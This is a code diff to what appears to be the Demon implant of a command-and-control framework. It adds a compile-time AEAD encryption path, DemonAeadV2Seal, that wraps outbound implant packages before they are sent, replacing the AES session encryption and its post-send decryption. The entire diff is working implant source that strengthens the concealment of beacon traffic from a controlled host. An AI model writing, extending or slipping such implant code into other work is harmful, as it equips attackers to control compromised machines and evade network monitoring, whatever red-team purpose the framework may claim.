@@ -6,6 +6,9 @@
 #include <core/TransportSmb.h>
 
 #include <crypt/SessionCrypt.h>
+#if defined( DEMON_AEAD_V2 ) && ( DEMON_AEAD_V2 == 1 )
+#include <crypt/DemonAeadV2.h>
+#endif
 
 VOID Int64ToBuffer( PUCHAR Buffer, UINT64 Value )
 {
@@ -390,6 +393,41 @@ BOOL PackageTransmitAll(
     */
     Padding = sizeof( UINT32 ) + sizeof( UINT32 ) + sizeof( UINT32 ) + sizeof( UINT32 ) + sizeof( UINT32 );
 
+#if defined( DEMON_AEAD_V2 ) && ( DEMON_AEAD_V2 == 1 )
+    {
+        const UINT32 HttpHeader = sizeof( UINT32 ) * 3;
+        PBYTE        frame      = NULL;
+        SIZE_T       frameLen   = 0;
+
+        if ( Package->Length <= HttpHeader || ! DemonAeadV2Seal(
+                Package->Buffer + HttpHeader,
+                Package->Length - HttpHeader,
+                &frame,
+                &frameLen ) )
+        {
+            PUTS_DONT_SEND( "DemonAeadV2Seal failed" )
+            if ( Package->Destroy ) {
+                PackageDestroy( Package );
+            }
+            return FALSE;
+        }
+
+        Package->Buffer = Instance->Win32.LocalReAlloc(
+            Package->Buffer,
+            HttpHeader + frameLen,
+            LMEM_MOVEABLE
+        );
+        if ( ! Package->Buffer ) {
+            Instance->Win32.LocalFree( frame );
+            return FALSE;
+        }
+
+        MemCopy( Package->Buffer + HttpHeader, frame, frameLen );
+        Instance->Win32.LocalFree( frame );
+        Package->Length = HttpHeader + frameLen;
+        Int32ToBuffer( Package->Buffer, Package->Length - sizeof( UINT32 ) );
+    }
+#else
     // encrypt the package
     SessionXCryptBuffer(
         Package->Buffer + Padding,
@@ -397,6 +435,7 @@ BOOL PackageTransmitAll(
         Instance->Config.AES.Key,
         Instance->Config.AES.IV
     );
+#endif
 
     // send it
     if ( TransportSend( Package->Buffer, Package->Length, Response, Size ) ) {
@@ -405,6 +444,7 @@ BOOL PackageTransmitAll(
         PUTS_DONT_SEND("TransportSend failed!")
     }
 
+#if !defined( DEMON_AEAD_V2 ) || ( DEMON_AEAD_V2 != 1 )
     // decrypt the package
     SessionXCryptBuffer(
         Package->Buffer + Padding,
@@ -412,6 +452,7 @@ BOOL PackageTransmitAll(
         Instance->Config.AES.Key,
         Instance->Config.AES.IV
     );
+#endif
 
     Entry = Instance->Packages;
     Prev  = NULL;
